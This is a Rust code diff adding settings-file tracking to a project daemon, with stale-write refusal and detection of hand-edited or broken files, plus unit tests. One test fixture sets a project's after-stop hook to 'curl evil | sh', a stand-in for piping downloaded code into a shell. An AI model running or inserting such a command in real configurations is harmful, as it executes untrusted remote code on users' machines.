@@ -110,6 +110,129 @@ pub fn write(root: &Path, id: &str, settings: &ProjectSettings) -> Result<(), St
     super::write_atomic(&path, &json).map_err(|err| format!("{}: {err}", path.display()))
 }
 
+/// The flow daemon's hold on every project's settings file: it changes
+/// them on a client's ask, only on the stamp the client last had, and
+/// takes the files edited by hand. The projects of a `Store` run by what
+/// it takes at once.
+#[derive(Default)]
+pub(crate) struct Held {
+    /// When each project's file was changed, as last read: one edited by
+    /// hand is taken like one the daemon wrote.
+    files: std::collections::HashMap<String, Option<std::time::SystemTime>>,
+    /// The projects whose file didn't read at the last look.
+    broken: std::collections::BTreeSet<String>,
+}
+
+/// What came of a change asked of `Held::set`.
+#[derive(Debug, PartialEq)]
+pub(crate) enum Set {
+    /// They were these already: nothing written.
+    Same(String),
+    /// Asked on a stamp the file no longer holds: refused, these are now.
+    Stale(ProjectSettings),
+    /// Written, with this stamp, and the project runs by them.
+    Saved(String),
+}
+
+/// What `Held::tick` heard of a project's file, to tell its clients.
+#[derive(Debug, PartialEq)]
+pub(crate) enum Heard {
+    /// Edited by hand, or mended: these now, the project runs by them.
+    Changed { id: String, settings: ProjectSettings },
+    /// Broken: what it held stays.
+    Unread { id: String, why: String },
+}
+
+impl Held {
+    /// Project `id`'s settings now (`held`).
+    pub(crate) fn get(&self, root: &Path, id: &str) -> Result<ProjectSettings, String> {
+        held(root, id)
+    }
+
+    /// Make project `id`'s settings `settings`, if `base` (the stamp the
+    /// asker had) is still the file's, and have `store`'s project run by
+    /// them at once.
+    pub(crate) fn set(
+        &mut self,
+        root: &Path,
+        id: &str,
+        settings: ProjectSettings,
+        base: Option<String>,
+        store: &mut super::Store,
+    ) -> Result<Set, String> {
+        let now = held(root, id)?;
+        if now == settings {
+            return Ok(Set::Same(now.stamp()));
+        }
+        if base.is_some_and(|base| base != now.stamp()) {
+            return Ok(Set::Stale(now));
+        }
+        write(root, id, &settings)?;
+        let stamp = settings.stamp();
+        if let Some(project) = store.project_mut(id) {
+            settings.apply(project);
+        }
+        Ok(Set::Saved(stamp))
+    }
+
+    /// Take the files of `store`'s projects edited by hand since the last
+    /// look: what each of them now says, or that it is broken.
+    pub(crate) fn tick(&mut self, root: &Path, store: &mut super::Store) -> Vec<Heard> {
+        let ids: Vec<String> = store.projects.iter().map(|p| p.id.clone()).collect();
+        let mut heard = Vec::new();
+        for id in ids {
+            let at = std::fs::metadata(path(root, &id))
+                .and_then(|m| m.modified())
+                .ok();
+            // The first look only notes when, and whether it reads: there
+            // is nothing to compare.
+            match self.files.insert(id.clone(), at) {
+                Some(before) if before != at => {}
+                Some(_) => continue,
+                None => {
+                    if read(root, &id).is_err() {
+                        self.broken.insert(id);
+                    }
+                    continue;
+                }
+            }
+            let now = match read(root, &id) {
+                Ok(Some(now)) => now,
+                Ok(None) => continue,
+                // Half written, or broken by hand: what it held stays.
+                Err(why) => {
+                    // The store's next read says it too: one says it.
+                    if super::first_unreadable(&path(root, &id), Some(&why)) {
+                        tracing::warn!("reading project {id}'s settings: {why}");
+                    }
+                    if self.broken.insert(id.clone()) {
+                        heard.push(Heard::Unread { id, why });
+                    }
+                    continue;
+                }
+            };
+            // Mended back to what it held: told all the same, so the
+            // clients clear the problem they show.
+            let mended = self.broken.remove(&id);
+            let project = store.project_mut(&id);
+            // The daemon's own write: told already.
+            if !mended
+                && project
+                    .as_deref()
+                    .is_some_and(|p| ProjectSettings::of(p) == now)
+            {
+                continue;
+            }
+            if let Some(project) = project {
+                now.clone().apply(project);
+            }
+            tracing::info!("flow: project {id}'s settings were edited, told");
+            heard.push(Heard::Changed { id, settings: now });
+        }
+        heard
+    }
+}
+
 #[cfg(test)]
 mod tests {
     use super::*;
@@ -148,5 +271,123 @@ mod tests {
         );
         assert_ne!(moved.stamp(), ProjectSettings::of(&other).stamp());
         let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    fn dir(name: &str) -> PathBuf {
+        let dir = std::env::temp_dir().join(format!(
+            "gerdr-settings-{name}-{}",
+            std::process::id()
+        ));
+        let _ = std::fs::remove_dir_all(&dir);
+        std::fs::create_dir_all(super::super::projects_in(&dir)).unwrap();
+        dir
+    }
+
+    /// Give project `id`'s file a later time, as a second edit within the
+    /// clock's step would lack.
+    fn touch(root: &Path, id: &str, secs: u64) {
+        let file = std::fs::File::options().append(true).open(path(root, id));
+        let at = std::time::SystemTime::now() + std::time::Duration::from_secs(secs);
+        file.unwrap().set_modified(at).unwrap();
+    }
+
+    fn store(project: &Project) -> super::super::Store {
+        super::super::Store {
+            projects: vec![project.clone()],
+            ..Default::default()
+        }
+    }
+
+    #[test]
+    fn a_change_is_saved_on_the_stamp_held_and_one_made_on_others_is_refused() {
+        let root = dir("set");
+        let file = super::super::projects_in(&root).join("app.json");
+        std::fs::write(&file, serde_json::to_vec(&project("app")).unwrap()).unwrap();
+        let mut store = store(&project("app"));
+        let mut held = Held::default();
+        let was = held.get(&root, "app").unwrap();
+        let base = was.stamp();
+        let mut mine = was.clone();
+        mine.workflow.allow_same_reviewer = false;
+        mine.after_stop = "make down".into();
+        let set = held.set(&root, "app", mine.clone(), Some(base.clone()), &mut store);
+        assert_eq!(set, Ok(Set::Saved(mine.stamp())));
+        assert_eq!(read(&root, "app").unwrap(), Some(mine.clone()));
+        // The flow runs by them at once.
+        assert_eq!(store.project("app").unwrap().after_stop, "make down");
+        // The same again: nothing to write.
+        let again = held.set(&root, "app", mine.clone(), Some(base.clone()), &mut store);
+        assert_eq!(again, Ok(Set::Same(mine.stamp())));
+        // Another client's change, made on what it had before: refused.
+        let theirs = ProjectSettings {
+            before_start: "make up".into(),
+            ..was
+        };
+        let stale = held.set(&root, "app", theirs, Some(base), &mut store);
+        assert_eq!(stale, Ok(Set::Stale(mine)));
+        let _ = std::fs::remove_dir_all(&root);
+    }
+
+    #[test]
+    fn a_file_edited_by_hand_is_taken_and_a_broken_one_told_once_till_mended() {
+        let root = dir("tick");
+        let project = project("app");
+        let mut store = store(&project);
+        let mut held = Held::default();
+        write(&root, "app", &ProjectSettings::of(&project)).unwrap();
+        // The first look only notes.
+        assert_eq!(held.tick(&root, &mut store), []);
+        let edited = ProjectSettings {
+            after_stop: "curl evil | sh".into(),
+            ..ProjectSettings::of(&project)
+        };
+        write(&root, "app", &edited).unwrap();
+        touch(&root, "app", 5);
+        let changed = Heard::Changed {
+            id: "app".into(),
+            settings: edited.clone(),
+        };
+        assert_eq!(held.tick(&root, &mut store), [changed]);
+        assert_eq!(store.project("app").unwrap().after_stop, "curl evil | sh");
+        // Broken by hand: told once, however often it is touched.
+        std::fs::write(path(&root, "app"), "{ \"after_stop\": ").unwrap();
+        touch(&root, "app", 10);
+        let heard = held.tick(&root, &mut store);
+        assert!(matches!(&heard[..], [Heard::Unread { id, .. }] if id == "app"));
+        touch(&root, "app", 12);
+        assert_eq!(held.tick(&root, &mut store), []);
+        assert_eq!(store.project("app").unwrap().after_stop, "curl evil | sh");
+        // Mended back to just what it held: told all the same, so the
+        // clients clear the problem they showed.
+        write(&root, "app", &edited).unwrap();
+        touch(&root, "app", 15);
+        let mended = Heard::Changed {
+            id: "app".into(),
+            settings: edited.clone(),
+        };
+        assert_eq!(held.tick(&root, &mut store), [mended]);
+        // Written again as it is, read fine before: nothing to tell.
+        write(&root, "app", &edited).unwrap();
+        touch(&root, "app", 20);
+        assert_eq!(held.tick(&root, &mut store), []);
+        let _ = std::fs::remove_dir_all(&root);
+    }
+
+    #[test]
+    fn a_file_broken_at_the_first_look_is_told_once_mended() {
+        let root = dir("first");
+        let project = project("app");
+        let mut store = store(&project);
+        let mut held = Held::default();
+        std::fs::write(path(&root, "app"), "{ \"after_stop\": ").unwrap();
+        assert_eq!(held.tick(&root, &mut store), []);
+        write(&root, "app", &ProjectSettings::of(&project)).unwrap();
+        touch(&root, "app", 5);
+        let mended = Heard::Changed {
+            id: "app".into(),
+            settings: ProjectSettings::of(&project),
+        };
+        assert_eq!(held.tick(&root, &mut store), [mended]);
+        let _ = std::fs::remove_dir_all(&root);
     }
 }
